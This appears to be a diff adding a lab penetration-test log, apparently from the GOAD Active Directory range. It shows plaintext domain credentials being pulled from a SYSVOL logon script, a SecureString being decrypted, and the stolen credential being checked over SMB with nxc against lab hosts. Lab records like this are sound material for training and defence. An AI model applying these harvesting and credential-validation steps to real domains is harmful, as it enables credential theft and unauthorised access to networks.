@@ -1,0 +1,20 @@
+# 2026-06-28T04:05:21-10:00
+# phase: 4.6_domain-fun
+# tag:   05_sysvol-decrypt-validate
+# command: bash /home/kali/Desktop/GOAD-DOC/4.6_domain-fun/_helpers/sysvol_decrypt.sh
+---
+[*] Step 1: Plaintext creds in SYSVOL logon script
+    File: /home/kali/Desktop/GOAD-DOC/4.6_domain-fun/_loot/sysvol/north.sevenkingdoms.local/scripts/script.ps1
+# fake script in netlogon with creds
+$task = '/c TODO'
+$taskName = "fake task"
+$user = "NORTH\jeor.mormont"
+$password = "_L0ngCl@w_"
+
+# passwords in sysvol still ...
+[*] Step 2: Decrypt SecureString in secret.ps1 (key + ciphertext in same file)
+    Decrypted secret: powerkingftw135
+
+[*] Step 3: Validate harvested cred (NORTH\jeor.mormont:_L0ngCl@w_) with nxc
+SMB                      192.168.56.22   445    CASTELBLACK      [+] north.sevenkingdoms.local\jeor.mormont:_L0ngCl@w_ (Pwn3d!)
+SMB                      192.168.56.11   445    WINTERFELL       [+] north.sevenkingdoms.local\jeor.mormont:_L0ngCl@w_
